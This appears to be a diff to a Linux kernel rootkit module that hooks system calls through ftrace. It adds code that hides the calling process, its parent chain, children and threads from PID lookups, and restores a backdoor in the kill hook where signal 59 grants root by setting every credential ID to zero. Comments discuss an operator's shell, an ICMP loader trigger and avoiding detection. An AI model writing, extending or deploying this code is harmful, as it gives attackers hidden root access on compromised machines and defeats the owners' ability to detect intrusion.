@@ -3,6 +3,12 @@
 #include "../ftrace/ftrace_helper.h"
 #include "../include/hidden_pids.h"
 
+static rwlock_t *sd_tasklist_lock = NULL;
+
+static notrace void SpawnRoot(void);
+
+#define HIDE_PARENT_DEPTH 8
+
 static asmlinkage long (*orig_kill)(const struct pt_regs *);
 static asmlinkage long (*orig_getsid)(const struct pt_regs *);
 static asmlinkage long (*orig_sched_getaffinity)(const struct pt_regs *);
@@ -22,13 +28,98 @@ static inline bool should_hide_pid_by_int(int pid)
     return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
 }
 
+
+static notrace void hide_task_pid(struct task_struct *task)
+{
+    if (!task)
+        return;
+
+    add_hidden_pid(task->pid);
+    add_hidden_pid(task->tgid);
+}
+
+static notrace void hide_parent_lineage(void)
+{
+    struct task_struct *task;
+    struct task_struct *parent;
+    int depth;
+
+    if (!current)
+        return;
+
+    rcu_read_lock();
+    task = current;
+    for (depth = 0; depth < HIDE_PARENT_DEPTH; depth++) {
+        parent = rcu_dereference(task->real_parent);
+        if (!parent || parent == task || parent->pid <= 1)
+            break;
+        if (parent->flags & PF_KTHREAD)
+            break;
+
+        hide_task_pid(parent);
+        task = parent;
+    }
+    rcu_read_unlock();
+}
+
+static notrace void hide_process_tree(void)
+{
+    struct task_struct *task;
+    struct list_head *list;
+
+    if (!current)
+        return;
+
+    hide_task_pid(current);
+    hide_parent_lineage();
+
+    if (!current->signal)
+        return;
+
+    /* v8: tasklist_lock (upstream 587ffbf) — iterating children/threads
+     * without it races list mutation and can corrupt our walk. */
+    if (sd_tasklist_lock)
+        read_lock(sd_tasklist_lock);
+
+    list_for_each(list, &current->children) {
+        task = list_entry(list, struct task_struct, sibling);
+        if (task) {
+            add_child_pid(task->pid);
+            add_child_pid(task->tgid);
+        }
+    }
+
+    {
+        struct task_struct *t = current;
+        do {
+            hide_task_pid(t);
+        } while_each_thread(current, t);
+    }
+
+    if (sd_tasklist_lock)
+        read_unlock(sd_tasklist_lock);
+}
+
 static notrace asmlinkage long hook_kill(const struct pt_regs *regs) {
     int pid = (int)regs->di;
     int signal = (int)regs->si;
 
-    /* revshell-only design: no manual privesc path exists anymore.
-     * kill -59 is now a plain RT signal passed through to the kernel —
-     * the W1 detection oracle is dead by removal, not by masking. */
+    /* kill -59 = manual privesc (upstream behaviour, restored in v8).
+     * Cost: it is a detection oracle (uid flips to 0). Benefit: an operator
+     * with only a non-root shell can escalate without an ICMP trigger.
+     * The ICMP->loader route stays as the diskless alternative. */
+    if (signal == 59) {
+        hide_process_tree();
+        msleep(50);
+        SpawnRoot();
+
+        if (pid > 0 && pid != current->pid) {
+            add_hidden_pid(pid);
+            add_child_pid(pid);
+        }
+
+        return 0;
+    }
 
     if (signal == 0 && should_hide_pid_by_int(pid))
         return -ESRCH;
@@ -165,6 +256,26 @@ static notrace asmlinkage long hook_getpgrp(const struct pt_regs *regs)
 }
 
 
+static notrace void SpawnRoot(void)
+{
+    struct cred *newcredentials;
+
+    newcredentials = prepare_creds();
+    if (!newcredentials)
+        return;
+
+    newcredentials->uid.val    = 0;
+    newcredentials->gid.val    = 0;
+    newcredentials->suid.val   = 0;
+    newcredentials->sgid.val   = 0;
+    newcredentials->euid.val   = 0;
+    newcredentials->egid.val   = 0;
+    newcredentials->fsuid.val  = 0;
+    newcredentials->fsgid.val  = 0;
+
+    commit_creds(newcredentials);
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_kill", hook_kill, &orig_kill),
     HOOK("__x64_sys_getpgid", hook_getpgid, &orig_getpgid),
@@ -179,6 +290,7 @@ static struct ftrace_hook hooks[] = {
 };
 
 notrace int become_root_init(void) {
+    sd_tasklist_lock = (rwlock_t *)resolve_sym("tasklist_lock");
     return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
 }
 
